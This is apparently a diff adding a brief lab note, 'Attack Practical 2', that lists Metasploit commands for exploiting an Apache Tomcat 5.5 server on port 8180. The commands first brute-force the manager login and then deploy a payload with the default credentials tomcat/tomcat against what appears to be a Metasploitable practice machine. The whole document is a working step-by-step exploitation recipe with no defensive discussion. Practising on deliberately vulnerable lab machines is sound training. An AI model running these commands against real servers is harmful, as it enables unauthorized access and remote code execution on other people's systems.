@@ -1,0 +1,17 @@
+Attack Practical 2:
+Exploiting Apache tomcat 5.5 version webserver using weak or default credentials for tomcat manager used
+
+sudo msfconsole
+search tomcat
+use auxiliary/scanner/http/tomcat_mgr_login
+set RHOSTS metasploitableosip
+set RPORT 8180
+run
+back
+search tomcat_mgr
+use exploit/multi/http/tomcat_mgr_deploy
+set RHOSTS metasploitableosip
+set RPORT 8180
+set HttpUsername tomcat
+set HttpPassword tomcat
+exploit
